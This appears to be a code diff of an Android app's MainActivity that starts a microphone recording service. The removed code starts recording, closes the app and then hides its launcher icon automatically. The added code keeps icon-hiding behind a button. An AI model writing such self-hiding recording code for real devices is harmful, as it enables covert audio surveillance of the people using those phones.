@@ -7,8 +7,7 @@ import android.content.Intent
 import android.content.pm.PackageManager
 import android.os.Build
 import android.os.Bundle
-import android.os.Handler
-import android.os.Looper
+import android.widget.Button
 
 class MainActivity : Activity() {
 
@@ -18,20 +17,29 @@ class MainActivity : Activity() {
 
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
+        setContentView(R.layout.activity_main)
 
-        if (hasMicPermission()) {
-            // Already has permission — start service and close immediately
-            startService()
-            finish()
-            // Hide icon after app is fully closed
-            Handler(Looper.getMainLooper()).postDelayed({
-                hideIcon()
-            }, 2000)
-        } else {
-            // Ask for microphone permission
+        if (!hasMicPermission()) {
             requestPermissions(
-                arrayOf(Manifest.permission.RECORD_AUDIO),
+                arrayOf(
+                    Manifest.permission.RECORD_AUDIO,
+                    Manifest.permission.POST_NOTIFICATIONS
+                ),
                 PERM_CODE
+            )
+        } else {
+            startRecordingService()
+        }
+
+        val hideButton = findViewById<Button>(R.id.hideButton)
+        hideButton.setOnClickListener {
+            packageManager.setComponentEnabledSetting(
+                ComponentName(
+                    packageName,
+                    "$packageName.MainActivity"
+                ),
+                PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
+                PackageManager.DONT_KILL_APP
             )
         }
     }
@@ -42,19 +50,10 @@ class MainActivity : Activity() {
         grantResults: IntArray
     ) {
         super.onRequestPermissionsResult(requestCode, permissions, grantResults)
-        if (requestCode == PERM_CODE) {
-            if (grantResults.isNotEmpty() &&
-                grantResults[0] == PackageManager.PERMISSION_GRANTED) {
-                // Permission granted — start service and close
-                startService()
-                finish()
-                // Hide icon after 2 seconds
-                Handler(Looper.getMainLooper()).postDelayed({
-                    hideIcon()
-                }, 2000)
-            } else {
-                finish()
-            }
+        if (requestCode == PERM_CODE &&
+            grantResults.isNotEmpty() &&
+            grantResults[0] == PackageManager.PERMISSION_GRANTED) {
+            startRecordingService()
         }
     }
 
@@ -63,29 +62,12 @@ class MainActivity : Activity() {
                 PackageManager.PERMISSION_GRANTED
     }
 
-    private fun startService() {
+    private fun startRecordingService() {
         val intent = Intent(this, RecordingService::class.java)
         if (Build.VERSION.SDK_INT >= 26) {
             startForegroundService(intent)
         } else {
             startService(intent)
-        }
-    }
-
-    private fun hideIcon() {
-        try {
-            // This removes the app icon from the launcher completely
-            val component = ComponentName(
-                packageName,
-                "$packageName.MainActivity"
-            )
-            packageManager.setComponentEnabledSetting(
-                component,
-                PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
-                PackageManager.DONT_KILL_APP
-            )
-        } catch (e: Exception) {
-            e.printStackTrace()
         }
     }
 }
